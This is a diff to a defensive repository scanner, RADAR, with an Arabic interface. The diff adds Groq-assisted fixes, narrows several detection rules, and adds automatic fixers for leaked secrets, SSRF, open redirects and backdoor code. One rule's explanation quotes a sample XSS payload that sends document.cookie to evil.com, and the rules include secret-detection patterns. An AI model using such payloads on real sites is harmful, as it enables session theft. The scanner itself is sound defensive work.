@@ -3,7 +3,7 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline' https://fonts.googleapis.com; font-src https://fonts.gstatic.com; img-src data: https://avatars.githubusercontent.com; connect-src https://api.github.com https://api.osv.dev; base-uri 'none'; form-action 'none'">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline' https://fonts.googleapis.com; font-src https://fonts.gstatic.com; img-src data: https://avatars.githubusercontent.com; connect-src https://api.github.com https://api.osv.dev https://api.groq.com; base-uri 'none'; form-action 'none'">
 <meta name="referrer" content="no-referrer">
 <meta name="robots" content="noindex, nofollow">
 <title>RADAR — فحص وإصلاح الثغرات</title>
@@ -203,6 +203,7 @@ select.field{width:auto}
       <select class="field" id="cat" aria-label="النوع"></select>
       <input class="field grow" id="q" type="search" placeholder="دوّر في اسم ملف أو ثغرة" aria-label="بحث">
       <label class="check hint" style="min-height:40px"><input type="checkbox" id="hideTests"> اخفي ملفات التست والأمثلة</label>
+      <button class="btn" id="aiBtn" type="button">Groq</button>
       <button class="btn" id="copyMd" type="button">انسخ التقرير</button>
       <button class="btn" id="dlMd" type="button">نزّل التقرير</button>
     </div>
@@ -241,6 +242,12 @@ pre.src em{font-style:normal;color:var(--mute);display:inline-block;min-width:3.
 .diff .note{font-size:14px;color:var(--mute)}
 .fixchk{display:flex;align-items:center;gap:8px;min-height:40px;font-weight:500;color:var(--blue);cursor:pointer}
 .fixchk input{width:20px;height:20px;accent-color:var(--blue)}
+.aibar{display:flex;flex-wrap:wrap;gap:8px 12px;align-items:center;border-top:1px dashed var(--line);padding:10px 12px}
+.aibar .btn{min-height:40px;border-color:var(--blue);color:var(--blue)}
+.aibar .btn[aria-busy=true]{opacity:.6;cursor:progress}
+.aibar .msg{font-size:14px;color:var(--mute)}
+.aibar .msg.bad{color:var(--red)}
+.tag.ai{color:var(--blue);border-color:var(--blue)}
 .more{margin:4px 0 0}
 .empty{padding:48px 0;text-align:center}
 .empty h3{font-size:24px;margin:0 0 8px}
@@ -258,6 +265,8 @@ pre.src em{font-style:normal;color:var(--mute);display:inline-block;min-width:3.
   <div class="wrap">
     <div><b id="dockN">0</b> إصلاح متحدد في <b id="dockF">0</b> ملف</div>
     <div class="acts">
+      <button class="btn" id="aiAll" type="button" hidden>صلّح الباقي بـ Groq</button>
+      <button class="btn" id="selAll" type="button">اختار الكل</button>
       <button class="btn" id="selSafe" type="button">الآمن بس</button>
       <button class="btn" id="selNone" type="button">الغي الكل</button>
       <button class="btn fix" id="openFix" type="button">صلّح وارفع على GitHub</button>
@@ -294,10 +303,41 @@ dialog::backdrop{background:rgb(0 0 0/.45)}
   </div>
 </dialog>
 
+<style>
+.foot{border-top:1px solid var(--line);padding:18px 0 96px;color:var(--mute);font-size:14px}
+.foot .wrap{display:flex;flex-wrap:wrap;gap:6px 18px;justify-content:space-between}
+</style>
+<footer class="foot"><div class="wrap"><span id="ver"></span><a href="https://github.com/malikelbialy/radar/blob/main/CHANGELOG.md" target="_blank" rel="noopener noreferrer">إيه الجديد في القواعد</a></div></footer>
+
+<dialog id="aiDlg" aria-labelledby="aiTitle">
+  <form class="dlg" id="aiForm" method="dialog">
+    <header><h2 id="aiTitle">إصلاح بـ Groq (اختياري)</h2></header>
+    <div class="body">
+      <p style="margin-top:0">الثغرات اللي مالهاش إصلاح ثابت، Groq يكتبلها إصلاح وأنت تراجعه قبل ما يترفع. المفتاح مجاني من <a href="https://console.groq.com/keys" target="_blank" rel="noopener noreferrer">console.groq.com/keys</a> وبيتخزن على الجهاز ده بس.</p>
+      <p class="warn">اللي بيتبعت لـ Groq: اسم الملف و60 سطر حوالين الثغرة بس — مش الريبو كله. لو الريبو فيه كود سري لعميل متستخدموش.</p>
+      <label class="hint" for="aiKey">Groq API key</label>
+      <input class="field mono" id="aiKey" type="password" dir="ltr" placeholder="gsk_…" autocomplete="off" spellcheck="false">
+      <label class="hint" for="aiModel" style="display:block;margin-top:12px">الموديل</label>
+      <select class="field" id="aiModel" style="width:100%">
+        <option value="openai/gpt-oss-120b">openai/gpt-oss-120b — الأدق في الكود</option>
+        <option value="llama-3.3-70b-versatile">llama-3.3-70b-versatile</option>
+        <option value="openai/gpt-oss-20b">openai/gpt-oss-20b — أسرع</option>
+        <option value="llama-3.1-8b-instant">llama-3.1-8b-instant — الأسرع</option>
+      </select>
+      <p class="err" id="aiErr" role="alert" hidden></p>
+    </div>
+    <footer>
+      <button class="btn" id="aiForget" type="button">امسح المفتاح</button>
+      <div style="display:flex;gap:8px"><button class="btn" id="aiCancel" type="button">رجوع</button><button class="btn fix" id="aiSave" type="button">حفظ</button></div>
+    </footer>
+  </form>
+</dialog>
+
 <script>
 /* RADAR — محرك الفحص والإصلاح (بدون أي خدمة مدفوعة) */
 const Kashef = (() => {
   'use strict';
+  const VERSION = '2026.12.10';
 
   const SEV = {
     critical: { w: 20, rank: 0, label: 'حرجة' },
@@ -321,7 +361,7 @@ const Kashef = (() => {
   /* ---------- اختيار الملفات ---------- */
   const SKIP_DIR = /(^|\/)(node_modules|\.git|vendor|Pods|build|dist|out|\.dart_tool|\.gradle|\.idea|\.vscode|coverage|\.next|\.nuxt|\.expo|bower_components|__pycache__|\.?venv|Carthage|DerivedData|\.fvm|\.pub-cache|\.symlinks|ephemeral)\//;
   const SCAN_EXT = /\.(m?js|cjs|jsx|ts|tsx|vue|svelte|astro|html?|php\d?|py|java|kt|kts|swift|m|mm|h|dart|xml|plist|rules|json|ya?ml|properties|gradle|rb|go|cs|sh|toml|ini|cfg|conf|txt|lock|mod)$/i;
-  const SCAN_NAME = /(^|\/)(\.env(\.[\w.-]+)?|Dockerfile|Podfile)$/;
+  const SCAN_NAME = /(^|\/)(\.env(\.[\w.-]+)?|\.gitignore|Dockerfile|Podfile)$/;
   const SKIP_FILE = /\.min\.(js|css)$|\.(g|freezed|gr|mocks)\.dart$|\.map$|(^|\/)(yarn\.lock|pnpm-lock\.yaml|Podfile\.lock|Cargo\.lock|Gemfile\.lock)$/i;
   const DEP_FILES = /(^|\/)(package\.json|package-lock\.json|pubspec\.yaml|pubspec\.lock|requirements\.txt|composer\.lock|build\.gradle(\.kts)?|go\.mod)$/;
   const MAX_BYTES = 512 * 1024;
@@ -477,7 +517,7 @@ const Kashef = (() => {
         return /location|search|hash|params|query|input|\.value|prompt|message|comment|name|data|res(ponse)?\b|json|user/i.test(rhs) ? 'high' : 'medium';
       },
       fix_: { safe: false, note: 'غيّرتها لـ textContent — لو كنت قاصد تعرض HTML (تاجات) راجع الشكل بعد الإصلاح.',
-        to: (m, line) => /</.test(m[3]) || /\+=/.test(m[2]) ? null : line.replace(/\.(innerHTML|outerHTML)(\s*=)/, '.textContent$2') } },
+        to: (m, line) => /</.test(m[3]) || /\+=/.test(m[2]) || /marked|markdown|md\.render|render|html|template|sanitize|purify/i.test(m[3]) ? null : line.replace(/\.(innerHTML|outerHTML)(\s*=)/, '.textContent$2') } },
     { id: 'insert-html', cat: 'web', sev: 'medium',
       title: 'insertAdjacentHTML / document.write بقيمة متغيرة',
       why: 'نفس خطر innerHTML: أي بيانات خارجية تتحقن ككود في الصفحة.',
@@ -752,7 +792,8 @@ const Kashef = (() => {
       title: 'طباعة بيانات حساسة في Logcat',
       why: 'أي حد يوصّل الموبايل بالكمبيوتر يشوف الـ Logs.',
       fix: 'امسح السطر أو اطبع في الـ debug بس: if (BuildConfig.DEBUG).',
-      files: R.jvm, re: /\bLog\.[vdiwe]\s*\([^)]*(password|passwd|token|secret|otp|cvv|card)/i },
+      files: R.jvm, re: /\bLog\.[vdiwe]\s*\([^)]*(password|passwd|token|secret|otp|cvv|card)/i,
+      when: (m, line) => !/BuildConfig\.DEBUG/.test(line) },
     { id: 'signing-secret', cat: 'android', sev: 'high',
       title: 'باسورد التوقيع (keystore) مكتوب في الريبو',
       why: 'مع ملف الـ keystore أي حد يقدر يوقّع نسخة مزيفة من تطبيقك ويطلع كأنها تحديث رسمي.',
@@ -812,7 +853,8 @@ const Kashef = (() => {
       title: 'Flutter: طباعة بيانات حساسة',
       why: 'print بيطلع في Logcat حتى في نسخة الـ release.',
       fix: 'استخدم debugPrint جوه if (kDebugMode) أو امسح السطر.',
-      files: R.dart, re: /\b(print|debugPrint|log)\s*\([^)]*(password|passwd|token|secret|otp)/i },
+      files: R.dart, re: /\b(print|debugPrint|log)\s*\([^)]*(password|passwd|token|secret|otp)/i,
+      when: (m, line) => !/assert\(\s*\(\)|kDebugMode/.test(line) },
     { id: 'dart-webview-js', cat: 'flutter', sev: 'low',
       title: 'WebView في Flutter بجافاسكريبت مفتوح على روابط خارجية',
       why: 'لو بتفتح روابط مش بتاعتك، الصفحة تقدر تتواصل مع التطبيق عن طريق الـ JavaScriptChannel.',
@@ -846,7 +888,7 @@ const Kashef = (() => {
       fix: 'القيم تبقى ? دايمًا. وأسماء الأعمدة والاتجاه (ORDER BY) اختارهم من قايمة مسموحة: const col = ["price","created_at"].includes(sort) ? sort : "created_at";',
       files: /\.(m?js|cjs|ts|dart|kt)$/i,
       mre: /`[^`]*\b(?:SELECT\s[^`]*?\sFROM|INSERT\s+INTO|UPDATE\s+\w+\s+SET|DELETE\s+FROM)\b[^`]*\$\{[^}]+\}[^`]*`/gi,
-      when: m => m[0].includes('\n') && !/^\$\{\s*(placeholders|cols|columns|fields|table|tableName)\s*\}$/.test((m[0].match(/\$\{[^}]+\}/g) || []).join('')) },
+      when: m => m[0].includes('\n') && (m[0].match(/\$\{[^}]+\}/g) || []).some(x => !/^\$\{\s*radarSqlId\(/.test(x)) && !/^\$\{\s*(placeholders|cols|columns|fields|table|tableName)\s*\}$/.test((m[0].match(/\$\{[^}]+\}/g) || []).join('')) },
     { id: 'nosql-where', cat: 'backend', sev: 'critical',
       title: 'MongoDB $where فيه متغيرات (JavaScript Injection)',
       why: '$where بيشغّل جافاسكريبت جوه قاعدة البيانات — أي مدخل يوصله يقدر يرجّع كل الداتا أو يوقّف السيرفر بلوب لا نهائي.',
@@ -870,15 +912,15 @@ const Kashef = (() => {
       why: 'أي حد يضيف الباراميتر ده للرابط يبقى أدمن. شرط NODE_ENV مش حماية — لو اتنسي على السيرفر الباب مفتوح للعالم.',
       fix: 'امسح الكود ده خالص. لو محتاجه في التجربة استخدم حساب أدمن تجريبي بدل باراميتر.',
       files: /\.(m?js|cjs|ts|py|php\d?)$/i,
-      mre: /if\s*\(?[^\n{]*(req\.(query|body|headers|params|cookies)|request\.(args|GET|headers)|\$_(GET|REQUEST|COOKIE))[^\n{]*\)?\s*[{:]?[^}]{0,160}?\b(role|is_?admin|isAdmin|admin)\b["']?\s*[:=]\s*(["']admin["']|(?:true|True|1)\b)/g },
+      mre: /if\s*\(?[^\n{]*(req\.(query|body|headers|params|cookies)|request\.(args|GET|headers)|\$_(GET|REQUEST|COOKIE))[^\n{]*\)?\s*[{:]?[^}]{0,160}?\b(role|is_?admin|isAdmin|admin)\b["']?\s*[:=]\s*(["']admin["']|(?:true|True|1)\b)/g,
+      when: m => !/if\s*\(\s*false\b/.test(m[0]) },
     { id: 'loose-compare', cat: 'backend', sev: 'high',
       title: 'مقارنة مفتاح سري بـ == أو من غير timingSafeEqual',
       why: 'لو المفتاح مش متظبط على السيرفر والهيدر مش مبعوت، undefined == undefined بترجع true والكل يدخل. والمقارنة العادية كمان بتسرّب المفتاح حرف حرف بالتوقيت.',
       fix: 'اتأكد إن المفتاح موجود الأول، وقارن بـ crypto.timingSafeEqual(Buffer.from(a), Buffer.from(b)).',
       files: /\.(m?js|cjs|ts)$/i,
       re: /(req\.(get|header)\(\s*["'][^"']*(key|token|secret|signature|auth)[^"']*["']\s*\)|req\.(headers|query|body)(\.[\w]*(key|token|secret|signature)\w*|\[["'][\w-]*(key|token|secret|signature)[\w-]*["']\]))\s*(!=|==)=?\s*[\w$.[\]"']+|[\w$.]*(key|token|secret|signature)\w*\s*(!=|==)=?\s*req\.(get|header|headers|query|body)/i,
-      when: m => /[^=!]==[^=]|!=[^=]/.test(m[0]) ? 'high' : 'medium',
-      fix_: { safe: false, note: 'غيّرت == لـ === — ولسه لازم تتأكد إن المفتاح متظبط على السيرفر.', to: (m, line) => /[^=!]==[^=]/.test(m[0]) ? line.replace(m[0], m[0].replace(/([^=!])==([^=])/, '$1===$2')) : null } },
+      when: (m, line) => /timingSafeEqual|\b[\w.]+\s*&&\s*req\.[^&|]*===/.test(line) ? false : /[^=!]==[^=]|!=[^=]/.test(m[0]) ? 'high' : 'medium' },
     { id: 'predictable-token', cat: 'backend', sev: 'high',
       title: 'توكن أو كود سري متكوّن من الوقت أو الـ ID',
       why: 'Date.now() والـ ID أرقام ممكن تتخمن — المهاجم يحسب توكن استرجاع الباسورد ويغيّر باسورد أي حد.',
@@ -911,13 +953,15 @@ const Kashef = (() => {
       why: 'اليوزر يقدر يبعت حقول إنت مش متوقعها زي role: "admin" أو balance أو verified وتتحفظ عادي.',
       fix: 'اختار الحقول المسموحة بس: const { name, phone } = req.body; واحفظهم هما بس.',
       files: /\.(m?js|cjs|ts)$/i,
-      re: /\.(create|insert\w*|update\w*|findByIdAndUpdate|findOneAndUpdate|set|save|upsert|build)\s*\([^;]*(?<![\w.])req\.body\s*[,)]|Object\.assign\s*\([^,]+,\s*req\.body\s*\)|\{\s*\.\.\.req\.body\s*[,}]/ },
+      re: /\.(create|insert\w*|update\w*|findByIdAndUpdate|findOneAndUpdate|set|save|upsert|build)\s*\([^;]*(?<![\w.])req\.body\s*[,)]|Object\.assign\s*\([^,]+,\s*req\.body\s*\)|\{\s*\.\.\.req\.body\s*[,}]/,
+      when: (m, line) => !/\.\.\.rest\s*\}\)\s*=>\s*rest\)\(req\.body\)/.test(line) },
     { id: 'path-traversal-2', cat: 'backend', sev: 'high',
       title: 'مسار ملف متكوّن من مدخلات اليوزر (Path Traversal)',
       why: 'path.join مبيمنعش ../ — المهاجم يطلب ../../.env أو ../config.js ويقرا أسرار السيرفر.',
       fix: 'استخدم path.basename(name)، أو اتأكد إن path.resolve(file).startsWith(path.resolve(UPLOAD_DIR) + path.sep).',
       files: /\.(m?js|cjs|ts|py)$/i,
       mre: /(\w+)\s*=\s*(?:path\.(?:join|resolve)|os\.path\.join)\s*\([^)]*(?:req\.(?:params|query|body)|request\.(?:args|form))[^)]*\)[\s\S]{0,400}?(?:sendFile|readFile\w*|createReadStream|download|unlink\w*|send_file|open)\s*\(\s*\1\b/g,
+      when: m => !/basename|secure_filename/.test(m[0].split('\n')[0]),
       fix_: { safe: true, note: 'اسم الملف بقى بيعدي على path.basename فمبقاش يقدر يطلع برّه الفولدر.',
         mto: m => m[0].replace(/(req\.(?:params|query|body)(?:\.\w+|\[["']\w+["']\]))/, 'path.basename(String($1))') } },
     { id: 'ssrf', cat: 'backend', sev: 'high',
@@ -970,7 +1014,7 @@ const Kashef = (() => {
       why: 'لو اليوزر كتب موقعه javascript:fetch("//evil.com?c="+document.cookie) وأي حد داس عليه، الكود يتنفذ في موقعك (XSS).',
       fix: 'اقبل الرابط بس لو بيبدأ بـ http:// أو https://: if (/^https?:\\/\\//i.test(url)) link.href = url;',
       files: R.web, re: /\.(href|src|action|formAction)\s*=\s*(?!\s*["'`])([\w$.[\]]+)\s*;?\s*$/,
-      when: (m, line) => !/location/.test(line) && /user|seller|profile|website|url|link|data|item|res|json|param|comment|review|post|author/i.test(m[2]),
+      when: (m, line) => !/location|\^https\?:/.test(line) && /user|seller|profile|website|url|link|data|item|res|json|param|comment|review|post|author/i.test(m[2]),
       fix_: { safe: true, note: 'الرابط بيتحط بس لو بيبدأ بـ http أو https.',
         to: (m, line) => line.replace(/^(\s*)(.*?)\s*=\s*([\w$.[\]]+)\s*;?\s*$/, (s, ind, lhs, rhs) => `${ind}if (/^https?:\\/\\//i.test(String(${rhs}))) ${lhs} = ${rhs};`) } },
     { id: 'origin-bypass', cat: 'web', sev: 'high',
@@ -1034,7 +1078,8 @@ const Kashef = (() => {
       why: 'أي تطبيق أو لينك (souq://pay?checkout=https://evil.com) يفتح صفحة خبيثة جوه تطبيقك بجافاسكريبت شغال.',
       fix: 'اتأكد إن الرابط على دومينك بالظبط قبل loadUrl: if (Uri.parse(url).host == "pay.your-domain.com") web.loadUrl(url)',
       files: R.jvm,
-      mre: /(?:val|var|String|final\s+String)\s+(\w+)\s*=\s*[^;\n]*(?:intent|getIntent\(\))[^;\n]*(?:getQueryParameter|getStringExtra|\.data|getData\(\)|extras)[^\n]*[\s\S]{0,400}?\.loadUrl\s*\(\s*\1\b|\.loadUrl\s*\(\s*[^)]*(?:intent|getIntent\(\))[^)]*(?:getQueryParameter|getStringExtra|data)/g },
+      mre: /(?:val|var|String|final\s+String)\s+(\w+)\s*=\s*[^;\n]*(?:intent|getIntent\(\))[^;\n]*(?:getQueryParameter|getStringExtra|\.data|getData\(\)|extras)[^\n]*[\s\S]{0,400}?\.loadUrl\s*\(\s*\1\b|\.loadUrl\s*\(\s*[^)]*(?:intent|getIntent\(\))[^)]*(?:getQueryParameter|getStringExtra|data)/g,
+      when: (m, l, ctx) => { const e = ctx.text.indexOf('\n', ctx.offset + m[0].length); return !/takeIf\s*\{[^}]*host\s*==|\.host\s*==/.test(ctx.text.slice(ctx.offset, e < 0 ? undefined : e)); } },
   ];
 
   // ملفات خطر وجودها في الريبو أصلًا (من غير ما نقراها)
@@ -1098,6 +1143,327 @@ const Kashef = (() => {
     return out;
   }
 
+
+  /* ---------- الإصلاحات التلقائية ---------- */
+  // كل fixer بيرجّع { to, safe, note, extra?, files? } أو null لو مفيش إصلاح أكيد
+  const lang = p => /\.(m?js|cjs|ts)$/i.test(p) ? 'js' : /\.(jsx|tsx|vue|svelte|astro|html?)$/i.test(p) ? 'web' : /\.py$/i.test(p) ? 'py'
+    : /\.php\d?$/i.test(p) ? 'php' : /\.rb$/i.test(p) ? 'rb' : /\.go$/i.test(p) ? 'go' : /\.dart$/i.test(p) ? 'dart' : /\.(kt|kts)$/i.test(p) ? 'kt'
+    : /\.java$/i.test(p) ? 'java' : /\.(swift|m|mm)$/i.test(p) ? 'swift' : /\.gradle(\.kts)?$/i.test(p) ? 'gradle' : 'other';
+  const isServerJs = (p, t) => lang(p) === 'js' && !/(^|\/)(public|static|www|assets|client|frontend|web|src\/(components|pages|app|views))\//i.test(p)
+    && (/(^|\/)(server|api|backend|functions|routes|controllers|middlewares?|services|lib)\//i.test(p) || /require\(\s*["'](express|fastify|koa|http|child_process|fs|mysql2?|pg|mongoose)|from\s+["'](express|fastify|koa|node:)|process\.env|app\.listen|module\.exports/.test(t));
+  const isServer = (p, t) => isServerJs(p, t) || ['py', 'php', 'rb', 'go'].includes(lang(p));
+  const snake = s => s.replace(/([a-z0-9])([A-Z])/g, '$1_$2').replace(/[^A-Za-z0-9]+/g, '_').replace(/^_|_$/g, '').toUpperCase();
+  function matchParen(t, open) {
+    let d = 0, q = null;
+    for (let k = open; k < t.length; k++) {
+      const c = t[k];
+      if (q) { if (c === '\\') k++; else if (c === q) q = null; continue; }
+      if (c === '"' || c === "'" || c === '`') q = c;
+      else if (c === '(') d++;
+      else if (c === ')' && --d === 0) return k;
+    }
+    return -1;
+  }
+  function topOffset(t) {
+    let off = 0;
+    const lines = t.split('\n');
+    for (const l of lines) { if (/^(#!|\s*['"]use (strict|client|server)['"];?\s*$|<\?php\s*$)/.test(l)) off += l.length + 1; else break; }
+    return off;
+  }
+  const top = (c, code, key) => ({ start: topOffset(c.text), end: topOffset(c.text), to: code, key });
+  const pyImport = (c, mod) => new RegExp('^\\s*import\\s+' + mod + '\\b|^\\s*from\\s+' + mod + '\\s+import', 'm').test(c.text) ? [] : [top(c, `import ${mod}\n`, 'py-import-' + mod)];
+  function literalAround(line, idx) {
+    for (let a = idx; a >= 0; a--) {
+      const q = line[a];
+      if (q === '"' || q === "'" || q === '`') {
+        const b = line.indexOf(q, Math.max(a + 1, idx));
+        if (b > a) return { a, b: b + 1, value: line.slice(a + 1, b) };
+      }
+    }
+    return null;
+  }
+  const lineFix = (c, to, safe, note, more = {}) => to == null || to === c.line ? null : { start: c.lineStart, end: c.lineStart + c.line.length, from: c.line, to, safe, note, ...more };
+  const envExpr = (l, n) => ({ js: `process.env.${n}`, py: `os.environ["${n}"]`, php: `getenv('${n}')`, rb: `ENV["${n}"]`, go: `os.Getenv("${n}")`, gradle: `System.getenv("${n}")` })[l];
+  const SECRET_ENV = { 'aws-key': 'AWS_ACCESS_KEY_ID', 'github-token': 'GITHUB_TOKEN', 'stripe-live': 'STRIPE_SECRET_KEY', 'bot-token': 'BOT_TOKEN', 'db-url': 'DATABASE_URL', 'jwt-secret': 'JWT_SECRET', 'google-key': 'GOOGLE_API_KEY' };
+
+  function secretToEnv(c) {
+    const l = lang(c.path);
+    if (!isServer(c.path, c.text) || !envExpr(l)) return null; // مفتاح جوه تطبيق أو موقع: لازم يتنقل لسيرفر، مفيش إصلاح سطر
+    const hitIdx = c.line.indexOf(c.m[c.rule.id === 'generic-secret' || c.rule.id === 'jwt-secret' ? 2 : 0]);
+    const lit = literalAround(c.line, hitIdx < 0 ? c.m.index : hitIdx);
+    if (!lit || /\$\{/.test(lit.value)) return null;
+    const before = c.line.slice(0, lit.a).match(/([A-Za-z_][\w]*)["']?\s*(?:[:=]|=>|,)\s*$/);
+    let name = SECRET_ENV[c.rule.id] || (before ? snake(before[1]) : 'APP_SECRET');
+    if (c.rule.id === 'ai-key') name = /^sk-ant/.test(lit.value) ? 'ANTHROPIC_API_KEY' : /^gsk_/.test(lit.value) ? 'GROQ_API_KEY' : 'OPENAI_API_KEY';
+    if (before && c.rule.id !== 'db-url' && c.rule.id !== 'jwt-secret' && /[a-z]/i.test(before[1]) && before[1].length > 2) name = snake(before[1]);
+    const to = c.line.slice(0, lit.a) + envExpr(l, name) + c.line.slice(lit.b);
+    return lineFix(c, to, false, `المفتاح اتشال من الكود وبقى بيتقري من متغير البيئة ${name}. غيّر المفتاح من لوحة الخدمة (لأنه اتكشف خلاص) وحط الجديد في ${name} على السيرفر.`, {
+      extra: l === 'py' ? pyImport(c, 'os') : [],
+      files: [{ file: '.env.example', append: `${name}=\n`, key: 'env-' + name }, { file: '.gitignore', ensure: ['.env', '.env.*', '!.env.example'] }] });
+  }
+
+  const FIXERS = {
+    'aws-key': secretToEnv, 'github-token': secretToEnv, 'ai-key': secretToEnv, 'stripe-live': secretToEnv, 'bot-token': secretToEnv,
+    'db-url': secretToEnv, 'jwt-secret': secretToEnv, 'generic-secret': secretToEnv,
+    'google-key': c => c.sev === 'high' ? secretToEnv(c) : null,
+
+    'secret-fallback': c => lineFix(c, c.line.replace(c.m[0], c.m[0].replace(/\s*(\|\||\?\?|\bor\b|,)\s*["'`][^"'`]*["'`]$/, '')), false,
+      'شيلت القيمة الاحتياطية — لو المتغير مش متظبط على السيرفر التطبيق هيقف بدل ما يشتغل بسر معروف.'),
+
+    'jwt-decode': c => {
+      if (c.sev !== 'critical') return null;
+      const at = c.line.indexOf('jwt.decode', c.m.index), open = c.line.indexOf('(', at), close = matchParen(c.line, open);
+      if (close < 0) return null;
+      const arg = c.line.slice(open + 1, close).split(',')[0].trim();
+      const sec = (c.text.match(/\b([\w.]*jwtSecret|[\w.]*JWT_SECRET|[\w.]*jwt_secret)\b/) || [])[1] || 'process.env.JWT_SECRET';
+      const call = `(() => { try { return jwt.verify(${arg}, ${sec}, { algorithms: ['HS256'] }); } catch (e) { return null; } })()`;
+      return lineFix(c, c.line.slice(0, at) + call + c.line.slice(close + 1), false, `بقى jwt.verify بالسر ${sec} — التوكن المزوّر بيرجع null فيترفض. لو بتستخدم RS256 غيّر الخوارزمية.`);
+    },
+
+    'backdoor': c => {
+      const s = c.m[0], i = s.search(/\bif\s*\(/);
+      if (i < 0) return null;
+      const open = s.indexOf('(', i), close = matchParen(s, open);
+      if (close < 0) return null;
+      return { start: c.offStart, end: c.offEnd, from: s, to: s.slice(0, open + 1) + 'false /* RADAR: باب خلفي اتقفل */ && (' + s.slice(open + 1, close) + ')' + s.slice(close), safe: true,
+        note: 'الشرط بقى false دايمًا فالباب الخلفي مبقاش بيشتغل. الأحسن تمسح البلوك كله بإيدك.' };
+    },
+
+    'loose-compare': c => {
+      const s = c.m[0], mm = s.match(/^([\s\S]+?)\s*(!=|==)=?\s*([\s\S]+)$/);
+      if (!mm) return null;
+      const [, a, op, b] = mm;
+      const reqSide = /req\./.test(a) ? a : b, secret = /req\./.test(a) ? b : a;
+      const expr = `(${secret.trim()} && ${reqSide.trim()} === ${secret.trim()})`;
+      return lineFix(c, c.line.replace(s, op === '!=' ? '!' + expr : expr), true, 'بقت مقارنة صارمة، ولو المفتاح مش متظبط على السيرفر الشرط بيفشل بدل ما يعدّي الكل.');
+    },
+
+    'predictable-token': c => {
+      const l = lang(c.path);
+      if (!/^\s*(?:(?:const|let|var|final|val)\s+)?[\w.$]+\s*=\s*[^;]+;?\s*$/.test(c.line)) return null;
+      const esm = /^\s*import\s[^;]*from\s/m.test(c.text);
+      const expr = l === 'js' ? (esm ? "crypto.randomUUID().replace(/-/g, '') + crypto.randomUUID().replace(/-/g, '')" : "require('crypto').randomBytes(32).toString('hex')")
+        : l === 'py' ? 'secrets.token_urlsafe(32)' : l === 'php' ? 'bin2hex(random_bytes(32))' : null;
+      if (!expr) return null;
+      return lineFix(c, c.line.replace(/(=\s*)[^;]+?(;?\s*)$/, `$1${expr}$2`), true, 'التوكن بقى عشوائي آمن 32 بايت — ميتخمنش.', { extra: l === 'py' ? pyImport(c, 'secrets') : [] });
+    },
+
+    'weak-random': c => {
+      const l = lang(c.path);
+      const esm = /^\s*import\s[^;]*from\s/m.test(c.text);
+      const repl = l === 'js' && isServerJs(c.path, c.text) && !esm ? "(require('crypto').randomInt(2 ** 32) / 2 ** 32)" : '(crypto.getRandomValues(new Uint32Array(1))[0] / 2 ** 32)';
+      if (l !== 'js' && l !== 'web') return null;
+      return lineFix(c, c.line.replace(/Math\.random\s*\(\s*\)/g, repl), true, 'نفس شكل Math.random (رقم من 0 لـ 1) بس من مولّد عشوائي آمن.');
+    },
+
+    'redos': c => {
+      const re = c.m[1];
+      if (!re || !/@/.test(re)) return null;
+      return lineFix(c, c.line.replace('/' + re + '/', '/^[^\\s@]+@[^\\s@]+\\.[^\\s@]{2,}$/'), true, 'Regex الإيميل اتغيّر لواحد بسيط من غير تكرار متداخل.');
+    },
+
+    'mass-assignment': c => {
+      const pick = '(({ role, roles, isAdmin, is_admin, admin, permissions, balance, credits, wallet, verified, isVerified, emailVerified, _id, uid, userId, createdAt, ...rest }) => rest)(req.body)';
+      const to = c.line.replace(/(?<![\w.])req\.body(?=\s*[,)}])/, pick);
+      return lineFix(c, to, false, 'الحقول الحساسة (role و isAdmin و balance و verified…) بتتشال من الطلب قبل الحفظ. لو عندك حقل حساس تاني ضيفه للقايمة.');
+    },
+
+    'path-traversal-2': null, // عنده fix_ جوه القاعدة
+
+    'ssrf': c => {
+      const l = lang(c.path);
+      if (l !== 'js' && l !== 'py') return null;
+      const s = c.m[0];
+      const re = /(\b(?:fetch|axios(?:\.(?:get|post|request))?|(?:got|needle|superagent|request)(?:\.(?:get|post))?|https?\.get|requests\.(?:get|post)|urlopen)\s*\(\s*)([^,)]+)/g;
+      let last = null, mm;
+      while ((mm = re.exec(s))) last = mm;
+      if (!last) return null;
+      const wrap = l === 'js' ? `radarSafeUrl(${last[2].trim()})` : `_radar_safe_url(${last[2].trim()})`;
+      const to = s.slice(0, last.index) + last[1] + wrap + s.slice(last.index + last[0].length);
+      const helper = l === 'js'
+        ? "// RADAR: بيمنع السيرفر يطلب عناوين داخلية (SSRF)\nfunction radarSafeUrl(input) {\n  const url = new URL(String(input));\n  const host = url.hostname.replace(/^\\[|\\]$/g, '');\n  if (!/^https?:$/.test(url.protocol) || /^(localhost|0\\.0\\.0\\.0|127\\.|10\\.|192\\.168\\.|169\\.254\\.|172\\.(1[6-9]|2\\d|3[01])\\.|::1$|f[cd][0-9a-f]{2}:|fe80:)/i.test(host) || /^\\d+$/.test(host)) throw new Error('URL not allowed');\n  return url.toString();\n}\n\n"
+        : "# RADAR: بيمنع السيرفر يطلب عناوين داخلية (SSRF)\nimport ipaddress as _radar_ip, socket as _radar_socket\nfrom urllib.parse import urlparse as _radar_urlparse\n\ndef _radar_safe_url(url):\n    u = _radar_urlparse(str(url))\n    if u.scheme not in ('http', 'https') or not u.hostname:\n        raise ValueError('URL not allowed')\n    for info in _radar_socket.getaddrinfo(u.hostname, None):\n        ip = _radar_ip.ip_address(info[4][0])\n        if ip.is_private or ip.is_loopback or ip.is_link_local or ip.is_reserved:\n            raise ValueError('URL not allowed')\n    return url\n\n";
+      return { start: c.offStart, end: c.offEnd, from: s, to, safe: false, note: 'الرابط بيعدي على فحص بيرفض localhost والشبكات الداخلية وعنوان مفاتيح السحابة. لو عندك دومينات معيّنة بس، حطها في قايمة أحسن.',
+        extra: [top(c, helper, 'radar-safe-url-' + l)] };
+    },
+
+    'open-redirect': c => {
+      const at = c.line.search(/\bredirect\s*\(/);
+      if (at < 0 || lang(c.path) === 'php') return null;
+      const open = c.line.indexOf('(', at), close = matchParen(c.line, open);
+      if (close < 0) return null;
+      const arg = c.line.slice(open + 1, close).trim();
+      return lineFix(c, c.line.slice(0, open + 1) + `/^\\/(?!\\/)/.test(String(${arg})) ? ${arg} : '/'` + c.line.slice(close), true, 'التحويل بقى للمسارات الداخلية بس (/...) — أي رابط برّه بيرجع للرئيسية.');
+    },
+
